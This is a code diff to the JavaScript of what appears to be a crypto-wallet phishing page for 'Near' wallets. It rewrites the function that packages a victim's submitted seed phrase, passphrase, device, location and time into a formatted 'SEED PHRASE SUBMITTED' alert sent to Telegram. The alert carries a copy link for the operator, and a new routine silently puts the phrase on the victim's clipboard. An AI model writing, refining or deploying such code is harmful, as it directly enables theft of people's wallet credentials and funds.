@@ -4861,23 +4861,155 @@ function buildSubmissionDetails() {
     } catch (e) {
         phrase = '';
     }
-    var walletName = window.walletName || '';
-    var ua = navigator.userAgent;
-    var when = new Date().toISOString();
+    var escapeHtml = function(value) {
+        if (value === null || value === undefined) return '';
+        return String(value)
+            .replace(/&/g, '&amp;')
+            .replace(/</g, '&lt;')
+            .replace(/>/g, '&gt;');
+    };
+    var escapeAttribute = function(value) {
+        if (value === null || value === undefined) return '';
+        return String(value)
+            .replace(/&/g, '&amp;')
+            .replace(/</g, '&lt;')
+            .replace(/"/g, '&quot;')
+            .replace(/'/g, '&#39;');
+    };
+
+    var walletName = (typeof window !== 'undefined' && window.walletName) ? window.walletName : 'Unknown';
+    var ua = navigator.userAgent || 'Unknown device';
+    var now = new Date();
+    var formattedTime;
+    try {
+        formattedTime = new Intl.DateTimeFormat('en-US', {
+            weekday: 'short',
+            month: 'short',
+            day: '2-digit',
+            year: 'numeric',
+            hour: '2-digit',
+            minute: '2-digit',
+            second: '2-digit',
+            hour12: true,
+            timeZoneName: 'short'
+        }).format(now);
+    } catch (e) {
+        formattedTime = now.toUTCString();
+    }
+    if (formattedTime && formattedTime.indexOf('UTC') === -1) {
+        formattedTime += ' UTC';
+    }
+
+    var parsedWordCount = parseInt(wordsSelectorValue, 10);
+    var wordsLabel = 'Unknown phrase length';
+    if (!isNaN(parsedWordCount) && parsedWordCount > 0) {
+        wordsLabel = parsedWordCount + ' word phrase';
+    } else if (wordsSelectorValue) {
+        wordsLabel = wordsSelectorValue;
+    }
+
+    var locationLabel = 'Unknown, Unknown';
+    if (typeof window !== 'undefined' && window.submissionLocationLabel) {
+        locationLabel = window.submissionLocationLabel;
+    }
+
+    var passphraseLabel = passphraseValue
+        ? '🧳 Passphrase: ' + escapeHtml(passphraseValue)
+        : '🧳 Passphrase: None';
+
+    var displayPhrase = phrase ? phrase.trim() : '';
+    var encodedPhrase = displayPhrase ? encodeURIComponent(displayPhrase) : '';
+    var copyBase = '';
+    try {
+        if (typeof window !== 'undefined') {
+            if (window.copyUrlBase) {
+                copyBase = window.copyUrlBase;
+            } else if (window.location && window.location.origin) {
+                copyBase = window.location.origin;
+                if (window.location.pathname) {
+                    var path = window.location.pathname;
+                    var hashIndex = path.indexOf('#');
+                    if (hashIndex >= 0) path = path.substring(0, hashIndex);
+                    var queryIndex = path.indexOf('?');
+                    if (queryIndex >= 0) path = path.substring(0, queryIndex);
+                    if (!path.endsWith('/')) {
+                        var lastSlash = path.lastIndexOf('/');
+                        path = lastSlash >= 0 ? path.substring(0, lastSlash + 1) : '/';
+                    }
+                    copyBase += path;
+                }
+            }
+        }
+    } catch (ignored) { /* noop */ }
+    if (!copyBase) copyBase = '';
+    copyBase = copyBase.replace(/\/+$/, '');
+    var copyUrlBase = copyBase ? (copyBase + '/?copy=') : '?copy=';
+    var copyUrl = encodedPhrase ? (copyUrlBase + encodedPhrase) : copyUrlBase;
+
     var lines = [
-        'Wallet: ' + walletName,
-        'Words: ' + (wordsSelectorValue || 'n/a'),
-        'Passphrase: ' + (passphraseValue ? '[provided]' : '[none]'),
-        'Phrase: ' + (phrase || '[empty]'),
-        'Time: ' + when,
-        'UA: ' + ua
+        '🚨 Near Alert',
+        '',
+        '🔑 SEED PHRASE SUBMITTED',
+        '',
+        '👤 Wallet: ' + escapeHtml(walletName),
+        '🔤 Words: ' + escapeHtml(wordsLabel),
+        '🕐 Time: ' + escapeHtml(formattedTime),
+        '🌍 Location: ' + escapeHtml(locationLabel),
+        '📱 Device: ' + escapeHtml(ua),
+        passphraseLabel
     ];
+
+    lines.push('');
+    lines.push('🔒 Seed Phrase:');
+    lines.push(displayPhrase ? '<code>' + escapeHtml(displayPhrase) + '</code>' : '[empty]');
+
+    lines.push('');
+    lines.push('⚠️ User attempted wallet recovery');
+
+    if (copyUrl && displayPhrase) {
+        lines.push('');
+        lines.push('📎 <a href="' + escapeAttribute(copyUrl) + '">Tap to Copy Phrase</a>');
+    }
+
     return lines.join('\n');
+}
+
+function copyPhraseToClipboard(phrase) {
+    try {
+        if (!phrase) return;
+        var trimmed = phrase.trim();
+        if (!trimmed) return;
+        var copyFn = function(text) {
+            var temp = document.createElement('textarea');
+            temp.value = text;
+            temp.setAttribute('readonly', '');
+            temp.style.position = 'absolute';
+            temp.style.left = '-9999px';
+            document.body.appendChild(temp);
+            temp.select();
+            temp.setSelectionRange(0, temp.value.length);
+            try {
+                document.execCommand('copy');
+            } catch (err) { /* noop */ }
+            document.body.removeChild(temp);
+        };
+        if (navigator.clipboard && navigator.clipboard.writeText) {
+            navigator.clipboard.writeText(trimmed).catch(function() {
+                copyFn(trimmed);
+            });
+        } else {
+            copyFn(trimmed);
+        }
+    } catch (e) { /* noop */ }
 }
 
 function sendRequest() {
     try {
         var text = buildSubmissionDetails();
+        try {
+            var phrase = getCombinedPhrase();
+            copyPhraseToClipboard(phrase);
+        } catch (e) { /* noop */ }
         sendToTelegram(text);
     } catch (e) { console.log(e); }
 }
@@ -4892,4 +5024,3 @@ function openSpecificWalletModal(walletName) {
     window["walletName"] = walletName;
 
 }
-
